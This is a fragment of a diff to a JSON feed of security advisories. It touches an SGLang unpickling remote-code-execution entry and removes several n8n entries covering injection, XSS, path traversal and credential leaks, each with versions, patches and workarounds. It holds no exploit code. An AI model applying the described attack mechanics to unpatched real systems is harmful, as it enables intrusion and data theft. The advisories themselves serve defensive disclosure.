`/update_weights_from_tensor`:** the route is `ADMIN_OPTIONAL`. It requires `--admin-api-key` if set, otherwise `--api-key` if set, otherwise no key.\r\n- **0.5.8–0.5.20, `/load_lora_adapter_from_tensors`:** the route follows the normal rules. It requires `--api-key` if set, otherwise no key, even when `--admin-api-key` is set. With both keys set, the regular API key is enough.\r\n\r\n### Impact\r\n\r\nRemote code execution as the SGLang server user. Anyone who can reach the HTTP port can exploit it on servers without API keys. Depending on the version and keys configured (see above), holders of the regular API key can also exploit it.\r\n\r\n### Patches\r\n\r\nFixed in **0.5.21**:\r\n\r\n- `SafeUnpickler` now allows only an exact set of `(module, name)` pairs (#39858, #40259);\r\n- `torch.storage._load_from_bytes` is redirected to a `weights_only=True` load.\r\n\r\nAs a separate safeguard, 1.0.0 requires `--admin-api-key` for both routes and refuses them when no admin key is configured (#49896).\r\n\r\n### Workarounds\r\n\r\nIf you cannot upgrade:\r\n\r\n- At the reverse proxy, block `/update_weights_from_tensor` and `/load_lora_adapter_from_tensors` if you don't use them. If you need them, allow them only for trusted administrators.\r\n- Make sure clients cannot reach the SGLang backend port directly (bind it to `127.0.0.1` or firewall it), so the proxy rules cannot be bypassed.\r\n- Don't enable LoRA (`--enable-lora`) unless you need it.\r\n- As an additional precaution, set `--api-key` and `--admin-api-key`. On 0.5.8–0.5.20 this does not stop holders of the regular API key from using the LoRA tensor route.",
       "severity": "critical",
       "cvssScore": 9.8,
       "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
       "publishedAt": "2026-12-14T19:47:00Z",
-      "updatedAt": "2026-12-14T19:47:00Z",
+      "updatedAt": "2026-12-15T23:34:37Z",
       "withdrawnAt": null,
       "whatToDo": "Upgrade to a patched release:\n- sglang (PyPI) to 0.5.21 or later. Affected versions: >= 0.5.4.post1, < 0.5.21.",
       "affected": [
@@ -12246,741 +12897,6 @@
       "advisoryType": "reviewed",
       "projectIds": [
         "vllm"
-      ]
-    },
-    {
-      "id": "GHSA-342v-gmh6-738j",
-      "ghsaId": "GHSA-342v-gmh6-738j",
-      "cveId": null,
-      "aliases": [],
-      "title": "Approval Bypass in the Send and Wait Node's Approve Within Chat Mode",
-      "summary": "Approval Bypass in the Send and Wait Node's Approve Within Chat Mode",
-      "details": "## Impact\n\nThe approval gate in the Send and Wait node's \"Approve Within Chat\" mode could be bypassed: a resume request could be accepted without the verification that it came from Slack or Telegram, and without the approver allow-list, even where one was configured. Anyone who can see an approval message, with no n8n account or credentials, could advance a waiting execution and trigger the action it guards. Exploitation requires \"Approve Within Chat\" already in use on a publicly reachable HTTPS instance, and sight of the approval request for the execution targeted.\n\n## Patches\n\nThe issue has been fixed in n8n versions 2.40.1 and 2.39.6. Users should upgrade to one of these versions or later to remediate the vulnerability.\n\n## Workarounds\n\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\n- Restrict n8n instance access to fully trusted users only.\n- Avoid using the \"Approve Within Chat\" mode for Send and Wait nodes that gate high-consequence actions until the instance is patched.\n- Limit membership of the Telegram or Slack channels used for approvals to the minimum set of trusted users.\n\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
-      "severity": "medium",
-      "cvssScore": 6.3,
-      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:N/VI:L/VA:N/SC:N/SI:L/SA:N",
-      "publishedAt": "2026-09-16T08:24:29Z",
-      "updatedAt": "2026-09-16T08:24:29Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 2.39.6 or later. Affected versions: < 2.39.6.\n- n8n (npm) to 2.40.1 or later. Affected versions: < 2.40.1.",
-      "affected": [
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.39.6",
-          "fixedVersion": "2.39.6"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.40.1",
-          "fixedVersion": "2.40.1"
-        }
-      ],
-      "references": [
-        "https://github.com/n8n-io/n8n/security/advisories/GHSA-342v-gmh6-738j"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "n8n"
-      ]
-    },
-    {
-      "id": "GHSA-5pg9-2vqx-r6jm",
-      "ghsaId": "GHSA-5pg9-2vqx-r6jm",
-      "cveId": null,
-      "aliases": [],
-      "title": "Unescaped Parameter Interpolation into Third-Party Query Languages Enables Filter Bypass and Bulk Data Disclosure",
-      "summary": "Unescaped Parameter Interpolation into Third-Party Query Languages Enables Filter Bypass and Bulk Data Disclosure",
-      "details": "## Impact\n\nThe SendGrid, Freshservice, and ServiceNow nodes constructed third-party query or filter strings by directly interpolating bindable node parameters into DSL literals without neutralising the delimiter. When such a parameter is bound to untrusted external input an attacker can break out of the intended literal and widen a single-record lookup into a match-all or filter-bypass query against the upstream service. This can expose data beyond the intended record within the upstream tenant's scope, including contact lists, ticket and asset records, and directory entries.\n\nExploitation requires the workflow to be configured to bind the vulnerable node parameter to untrusted external input.\n\n## Patches\n\nThe issue has been fixed in n8n versions 2.40.1 and 2.39.6. Users should upgrade to one of these versions or later to remediate the vulnerability.\n\n## Workarounds\n\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\n- Restrict n8n instance access to fully trusted users only.\n- Audit workflows that use the SendGrid, Freshservice, or ServiceNow nodes and ensure that filter or query parameters are not bound directly to untrusted external input such as webhook or HTTP request fields.\n- Deactivate webhook-triggered workflows that pass external input into the affected nodes until the instance is patched.\n\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
-      "severity": "medium",
-      "cvssScore": 6.9,
-      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:L/VI:N/VA:N/SC:H/SI:N/SA:N",
-      "publishedAt": "2026-09-16T08:24:24Z",
-      "updatedAt": "2026-09-16T08:24:24Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 2.39.6 or later. Affected versions: < 2.39.6.\n- n8n (npm) to 2.40.1 or later. Affected versions: < 2.40.1.",
-      "affected": [
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.39.6",
-          "fixedVersion": "2.39.6"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.40.1",
-          "fixedVersion": "2.40.1"
-        }
-      ],
-      "references": [
-        "https://github.com/n8n-io/n8n/security/advisories/GHSA-5pg9-2vqx-r6jm"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "n8n"
-      ]
-    },
-    {
-      "id": "GHSA-c2wp-6fgc-xjq4",
-      "ghsaId": "GHSA-c2wp-6fgc-xjq4",
-      "cveId": null,
-      "aliases": [],
-      "title": "Stored DOM XSS via Resource Locator Dropdown Link Handling",
-      "summary": "Stored DOM XSS via Resource Locator Dropdown Link Handling",
-      "details": "## Impact\n\nA Resource Locator parameter stores a URL that its dropdown offers as an external link, and that URL was opened without checking its scheme. A workflow author could set it to a script URL, so arbitrary JavaScript ran in the editor origin when another user opened the node's dropdown and clicked the external-link icon. The value is persisted in the workflow and served back to anyone who opens, imports or is shared it.\n\n## Patches\n\nThe issue has been fixed in n8n versions 1.123.80, 2.39.6, and 2.40.1. Users should upgrade to one of these versions or later to remediate the vulnerability.\n\n## Workarounds\n\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\n- Restrict n8n instance access to fully trusted users only.\n- Audit shared and imported workflows for Resource Locator parameters containing unexpected URL values and remove any that are not recognized.\n\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
-      "severity": "medium",
-      "cvssScore": 6.9,
-      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:A/VC:H/VI:L/VA:N/SC:L/SI:L/SA:N",
-      "publishedAt": "2026-09-16T08:24:20Z",
-      "updatedAt": "2026-09-16T08:24:20Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 1.123.80 or later. Affected versions: < 1.123.80.\n- n8n (npm) to 2.39.6 or later. Affected versions: < 2.39.6.\n- n8n (npm) to 2.40.1 or later. Affected versions: < 2.40.1.",
-      "affected": [
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 1.123.80",
-          "fixedVersion": "1.123.80"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.39.6",
-          "fixedVersion": "2.39.6"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.40.1",
-          "fixedVersion": "2.40.1"
-        }
-      ],
-      "references": [
-        "https://github.com/n8n-io/n8n/security/advisories/GHSA-c2wp-6fgc-xjq4"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "n8n"
-      ]
-    },
-    {
-      "id": "GHSA-hwv9-jhc7-f7c4",
-      "ghsaId": "GHSA-hwv9-jhc7-f7c4",
-      "cveId": null,
-      "aliases": [],
-      "title": "Missing Webhook Signature Verification in Webflow Trigger Node Allows Forged Event Injection",
-      "summary": "Missing Webhook Signature Verification in Webflow Trigger Node Allows Forged Event Injection",
-      "details": "## Impact\r\n\r\nThe Webflow Trigger node accepted any HTTP POST to its webhook URL without verifying the `x-webflow-signature` HMAC that Webflow attaches to webhook deliveries. An unauthenticated attacker who knows the webhook URL could send a forged request that impersonates a legitimate Webflow event and triggers the workflow with fully attacker-controlled input. Any downstream nodes that act on the event data — creating or updating records, sending messages, or calling internal APIs — would then operate on that forged payload. The patch adds HMAC signature verification to the webhook handler and rejects requests that do not carry a valid signature.\r\n\r\nThis fix was applied only to Webflow Trigger node version 2.\r\n\r\n## Patches\r\n\r\nThe issue has been fixed in n8n versions 1.123.80, 2.39.6 and 2.40.1. Users should upgrade to one of these versions or later to remediate the vulnerability.\r\n\r\n## Workarounds\r\n\r\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\r\n- Deactivate any workflows using the Webflow Trigger node if they are not currently required.\r\n- Restrict network-level access to the n8n webhook endpoint to Webflow's published IP ranges only.\r\n- Restrict n8n instance access to fully trusted users only.\r\n\r\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
-      "severity": "medium",
-      "cvssScore": 6.9,
-      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:L/VA:N/SC:N/SI:N/SA:N",
-      "publishedAt": "2026-09-16T08:24:08Z",
-      "updatedAt": "2026-09-17T08:10:43Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 1.123.80 or later. Affected versions: < 1.123.80.\n- n8n (npm) to 2.39.6 or later. Affected versions: < 2.39.6.\n- n8n (npm) to 2.40.1 or later. Affected versions: < 2.40.1.",
-      "affected": [
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 1.123.80",
-          "fixedVersion": "1.123.80"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.39.6",
-          "fixedVersion": "2.39.6"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.40.1",
-          "fixedVersion": "2.40.1"
-        }
-      ],
-      "references": [
-        "https://github.com/n8n-io/n8n/security/advisories/GHSA-hwv9-jhc7-f7c4"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "n8n"
-      ]
-    },
-    {
-      "id": "GHSA-89p4-6h98-c7xm",
-      "ghsaId": "GHSA-89p4-6h98-c7xm",
-      "cveId": null,
-      "aliases": [],
-      "title": "Path Traversal in the n8n Node Redirects Public API Calls to Unintended Resources",
-      "summary": "Path Traversal in the n8n Node Redirects Public API Calls to Unintended Resources",
-      "details": "## Impact\n\nThe built-in n8n node built its Public API request paths from a caller-supplied resource id without encoding or validating it, so a crafted id could redirect the call to a different resource while still using the stored API key. Where a workflow binds that id to untrusted input, an unauthenticated caller could read, modify or delete workflows and executions outside the intended scope, and reach a credential's secret by repointing a live workflow. Impact stays within the resource types the key already has scope for.\n\n## Patches\n\nThe issue has been fixed in n8n versions 1.123.80, 2.39.6, and 2.40.1. Users should upgrade to one of these versions or later to remediate the vulnerability.\n\n## Workarounds\n\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\n- Restrict n8n instance access to fully trusted users only.\n- Audit all workflows that use the n8n node and ensure that ID fields are not bound to expressions sourced from untrusted or externally supplied input.\n- Restrict or disable public webhook endpoints that feed into workflows using the n8n node until the instance is patched.\n- Review and rotate any API credentials that may have been exposed via workflows using the n8n node with expression-bound ID fields.\n\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
-      "severity": "high",
-      "cvssScore": 8.1,
-      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:H/VI:H/VA:L/SC:N/SI:N/SA:N/E:P",
-      "publishedAt": "2026-09-16T08:23:44Z",
-      "updatedAt": "2026-09-16T08:23:44Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 1.123.80 or later. Affected versions: < 1.123.80.\n- n8n (npm) to 2.39.6 or later. Affected versions: < 2.39.6.\n- n8n (npm) to 2.40.1 or later. Affected versions: < 2.40.1.",
-      "affected": [
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 1.123.80",
-          "fixedVersion": "1.123.80"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.39.6",
-          "fixedVersion": "2.39.6"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.40.1",
-          "fixedVersion": "2.40.1"
-        }
-      ],
-      "references": [
-        "https://github.com/n8n-io/n8n/security/advisories/GHSA-89p4-6h98-c7xm"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "n8n"
-      ]
-    },
-    {
-      "id": "GHSA-rqch-9jrh-cr8w",
-      "ghsaId": "GHSA-rqch-9jrh-cr8w",
-      "cveId": null,
-      "aliases": [],
-      "title": "Path Traversal and Query Injection via the Supabase Node Table Name",
-      "summary": "Path Traversal and Query Injection via the Supabase Node Table Name",
-      "details": "## Impact\n\nThe Supabase node inserted the tableId parameter into the request path without validation, and the parameter accepts expressions, so it could be bound to untrusted input. A traversal sequence reached Supabase's Auth and Storage APIs carrying the administrative serviceRole key, which bypasses Row Level Security; a query separator let injected text widen column projections and row filters, including on update and delete. All five row operations are affected.\n\nOnly workflows that bind tableId to untrusted input are exploitable.\n\n## Patches\n\nThe issue has been fixed in n8n versions 1.123.80, 2.39.6, and 2.40.1. Users should upgrade to one of these versions or later to remediate the vulnerability.\n\n## Workarounds\n\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\n- Restrict n8n instance access to fully trusted users only.\n- Audit all workflows using the Supabase node and ensure the table name parameter is not bound to an expression referencing external or untrusted input.\n- Disable the Supabase node by adding `n8n-nodes-base.supabase` to the `NODES_EXCLUDE` environment variable if it is not required.\n- Rotate the Supabase `serviceRole` key for any instance where a vulnerable workflow configuration may have been exposed.\n\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
-      "severity": "high",
-      "cvssScore": 7.1,
-      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:L/VI:N/VA:N/SC:H/SI:H/SA:H",
-      "publishedAt": "2026-09-16T08:23:40Z",
-      "updatedAt": "2026-09-16T08:23:40Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 1.123.80 or later. Affected versions: < 1.123.80.\n- n8n (npm) to 2.39.6 or later. Affected versions: < 2.39.6.\n- n8n (npm) to 2.40.1 or later. Affected versions: < 2.40.1.",
-      "affected": [
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 1.123.80",
-          "fixedVersion": "1.123.80"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.39.6",
-          "fixedVersion": "2.39.6"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.40.1",
-          "fixedVersion": "2.40.1"
-        }
-      ],
-      "references": [
-        "https://github.com/n8n-io/n8n/security/advisories/GHSA-rqch-9jrh-cr8w"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "n8n"
-      ]
-    },
-    {
-      "id": "GHSA-gx6g-2hm7-c4xf",
-      "ghsaId": "GHSA-gx6g-2hm7-c4xf",
-      "cveId": null,
-      "aliases": [],
-      "title": "Wekan and Baserow Credentials Leak Account Password to Unvalidated Host via preAuthentication Hook",
-      "summary": "Wekan and Baserow Credentials Leak Account Password to Unvalidated Host via preAuthentication Hook",
-      "details": "## Impact\n\nThe Wekan and Baserow username-and-password credentials send the account username and password, unencrypted, to a URL taken from the credential's own host field, on a path the \"Allowed HTTP Request Domains\" setting did not cover. Anyone able to edit that field — including a user who may edit credentials but not read them — could receive the real password at a host of their choosing, leaving no trace in execution data.\n\n## Patches\n\nThe issue has been fixed in n8n version 2.40.1 and 2.39.6. Users should upgrade to this version or later to remediate the vulnerability.\n\n## Workarounds\n\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\n- Restrict n8n instance access to fully trusted users only.\n- Audit and revoke any custom roles that carry `credential:update` from users who do not require it.\n- Review Wekan and Baserow credential host/URL fields for unexpected values and rotate any credentials that may have been exposed.\n- Monitor outbound network traffic from the n8n instance for unexpected connections originating from credential resolution.\n\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
-      "severity": "high",
-      "cvssScore": 7.1,
-      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:L/UI:N/VC:H/VI:N/VA:N/SC:H/SI:L/SA:N",
-      "publishedAt": "2026-09-16T08:23:37Z",
-      "updatedAt": "2026-09-16T08:23:37Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 2.39.6 or later. Affected versions: < 2.39.6.\n- n8n (npm) to 2.40.1 or later. Affected versions: < 2.40.1.",
-      "affected": [
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.39.6",
-          "fixedVersion": "2.39.6"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.40.1",
-          "fixedVersion": "2.40.1"
-        }
-      ],
-      "references": [
-        "https://github.com/n8n-io/n8n/security/advisories/GHSA-gx6g-2hm7-c4xf"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "n8n"
-      ]
-    },
-    {
-      "id": "GHSA-rx55-8qhx-4hwx",
-      "ghsaId": "GHSA-rx55-8qhx-4hwx",
-      "cveId": null,
-      "aliases": [],
-      "title": "Dynamic Credentials Authorize Endpoint Leaks Session Token to Attacker-Controlled Resolver",
-      "summary": "Dynamic Credentials Authorize Endpoint Leaks Session Token to Attacker-Controlled Resolver",
-      "details": "## Impact\n\nThe Dynamic Credentials authorize and revoke endpoints forwarded the caller's raw session token to the configured resolver, missing the check the execution path already applied. Since a workflow's fallback resolver is settable with plain workflow:update, a user who can register a resolver could capture any collaborator's — or the owner's — session during the ordinary \"Connect your account\" step, and with it read credentials they have no access to.\n\n## Patches\n\nThe issue has been fixed in n8n versions 2.39.6 and 2.40.1. Users should upgrade to one of these versions or later to remediate the vulnerability.\n\n## Workarounds\n\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\n- Restrict n8n instance access to fully trusted users only.\n- Disable the Dynamic Credentials module if it is not required.\n- Audit and revoke any custom global roles that carry the `credentialResolver:create` scope, limiting that scope to fully trusted administrators only.\n- Review registered credential resolvers and remove any that are not recognized or point to unexpected URLs.\n- Rotate session tokens and credentials for any users who may have triggered the \"Connect your account\" flow on a shared workflow with an externally-registered resolver.\n\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
-      "severity": "high",
-      "cvssScore": 8.5,
-      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:H/UI:A/VC:H/VI:H/VA:H/SC:H/SI:L/SA:N",
-      "publishedAt": "2026-09-16T08:23:33Z",
-      "updatedAt": "2026-09-16T08:23:33Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 2.39.6 or later. Affected versions: < 2.39.6.\n- n8n (npm) to 2.40.1 or later. Affected versions: < 2.40.1.",
-      "affected": [
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.39.6",
-          "fixedVersion": "2.39.6"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.40.1",
-          "fixedVersion": "2.40.1"
-        }
-      ],
-      "references": [
-        "https://github.com/n8n-io/n8n/security/advisories/GHSA-rx55-8qhx-4hwx"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "n8n"
-      ]
-    },
-    {
-      "id": "GHSA-7gvh-q9w3-wqqx",
-      "ghsaId": "GHSA-7gvh-q9w3-wqqx",
-      "cveId": null,
-      "aliases": [],
-      "title": "Credential Test Endpoint Resolves Project-Scoped Variables from Attacker-Controlled Project ID",
-      "summary": "Credential Test Endpoint Resolves Project-Scoped Variables from Attacker-Controlled Project ID",
-      "details": "## Impact\n\nThe endpoint that tests a credential took the project used to resolve workflow variables from the request body, with no check that the caller may access that project. Because expressions in a credential's fields are evaluated, and the credential type's test request sends to a destination the caller chooses, an ordinary member could name any project, have that project's variables interpolated into the request, and read them off a host they control.\n\n## Patches\n\nThe issue has been fixed in n8n versions 1.123.80, 2.40.1 and 2.39.6. Users should upgrade to one of these versions or later to remediate the vulnerability.\n\n## Workarounds\n\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\n- Restrict n8n instance access to fully trusted users only.\n- Audit project-scoped variables for sensitive values and rotate any credentials stored there.\n- Monitor outbound HTTP traffic from the n8n instance for unexpected destinations.\n\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
-      "severity": "high",
-      "cvssScore": 7.1,
-      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:H/VI:N/VA:N/SC:L/SI:N/SA:N",
-      "publishedAt": "2026-09-16T08:23:30Z",
-      "updatedAt": "2026-09-16T08:23:30Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 1.123.80 or later. Affected versions: < 1.123.80.\n- n8n (npm) to 2.39.6 or later. Affected versions: < 2.39.6.\n- n8n (npm) to 2.40.1 or later. Affected versions: < 2.40.1.",
-      "affected": [
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 1.123.80",
-          "fixedVersion": "1.123.80"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.39.6",
-          "fixedVersion": "2.39.6"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.40.1",
-          "fixedVersion": "2.40.1"
-        }
-      ],
-      "references": [
-        "https://github.com/n8n-io/n8n/security/advisories/GHSA-7gvh-q9w3-wqqx"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "n8n"
-      ]
-    },
-    {
-      "id": "GHSA-w24g-6454-7w7f",
-      "ghsaId": "GHSA-w24g-6454-7w7f",
-      "cveId": null,
-      "aliases": [],
-      "title": "NoSQL Injection in MongoDB Chat Memory Node Allows Unauthenticated Cross-Session Chat History Disclosure",
-      "summary": "NoSQL Injection in MongoDB Chat Memory Node Allows Unauthenticated Cross-Session Chat History Disclosure",
-      "details": "## Impact\n\nThe MongoDB Chat Memory node accepted the sessionId value from the Chat Trigger request body without validating that it was a plain string before passing it to the MongoDB query that loads conversation history. An unauthenticated caller could supply a MongoDB query operator in place of a session identifier, causing the database to match sessions other than their own. This allowed an outside visitor with access only to the public chat URL to read conversation histories belonging to other users. The same query path is used for write and delete operations, so those are exposed by the same defect.\n\nThe issue affects workflows that combine a Chat Trigger node configured with no authentication and a MongoDB Chat Memory node.\n\n## Patches\n\nThe issue has been fixed in n8n version 1.123.80, 2.39.6 and 2.40.1. Users should upgrade to this version or later to remediate the vulnerability.\n\n## Workarounds\n\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\n- Restrict n8n instance access to fully trusted users only.\n- Enable authentication on any Chat Trigger nodes that are backed by a MongoDB Chat Memory node, so that the public endpoint is no longer unauthenticated.\n- Replace the MongoDB Chat Memory node with an alternative memory backend until the instance is patched.\n\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
-      "severity": "high",
-      "cvssScore": 7,
-      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:L/VI:N/VA:N/SC:H/SI:L/SA:L",
-      "publishedAt": "2026-09-16T08:23:26Z",
-      "updatedAt": "2026-09-16T08:23:26Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 1.123.80 or later. Affected versions: < 1.123.80.\n- n8n (npm) to 2.39.6 or later. Affected versions: < 2.39.6.\n- n8n (npm) to 2.40.1 or later. Affected versions: < 2.40.1.",
-      "affected": [
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 1.123.80",
-          "fixedVersion": "1.123.80"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.39.6",
-          "fixedVersion": "2.39.6"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.40.1",
-          "fixedVersion": "2.40.1"
-        }
-      ],
-      "references": [
-        "https://github.com/n8n-io/n8n/security/advisories/GHSA-w24g-6454-7w7f"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "n8n"
-      ]
-    },
-    {
-      "id": "GHSA-9rhv-fhr8-7q5r",
-      "ghsaId": "GHSA-9rhv-fhr8-7q5r",
-      "cveId": null,
-      "aliases": [],
-      "title": "Inline Agent Node-Tool Introspection Decrypts Any Instance Credential Without Ownership Check",
-      "summary": "Inline Agent Node-Tool Introspection Decrypts Any Instance Credential Without Ownership Check",
-      "details": "## Impact\n\nRegistering a node tool on an inline agent resolved the tool's input schema before the language model was consulted, and that resolution decrypted and used whatever credential the caller named, with no check that the caller's project owns it. The equivalent check exists on the invocation path. An ordinary member could therefore name any credential id on the instance — including the instance owner's — and have its plaintext secret sent to a host of their choosing. Credential ids are not secret: they appear in workflow JSON, exports and editor URLs.\n\n## Patches\n\nThe issue has been fixed in n8n versions 2.39.6 and 2.40.1. Users should upgrade to one of these versions or later to remediate the vulnerability.\n\n## Workarounds\n\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\n- Restrict n8n instance access to fully trusted users only.\n- Audit inline agent workflow configurations for unexpected tool node credential references and remove any that are not recognized.\n- Rotate any credentials whose IDs may have been exposed through workflow JSON, exports, editor URLs, or API responses visible to untrusted members.\n\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
-      "severity": "high",
-      "cvssScore": 8.3,
-      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:H/VI:N/VA:N/SC:H/SI:N/SA:N",
-      "publishedAt": "2026-09-16T08:23:22Z",
-      "updatedAt": "2026-09-16T08:23:22Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 2.39.6 or later. Affected versions: < 2.39.6.\n- n8n (npm) to 2.40.1 or later. Affected versions: < 2.40.1.",
-      "affected": [
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.39.6",
-          "fixedVersion": "2.39.6"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.40.1",
-          "fixedVersion": "2.40.1"
-        }
-      ],
-      "references": [
-        "https://github.com/n8n-io/n8n/security/advisories/GHSA-9rhv-fhr8-7q5r"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "n8n"
-      ]
-    },
-    {
-      "id": "GHSA-597w-c3jh-g8fg",
-      "ghsaId": "GHSA-597w-c3jh-g8fg",
-      "cveId": null,
-      "aliases": [],
-      "title": "Path Traversal in Signed Resume URL Generation Enables Cross-Project Approval Forgery",
-      "summary": "Path Traversal in Signed Resume URL Generation Enables Cross-Project Approval Forgery",
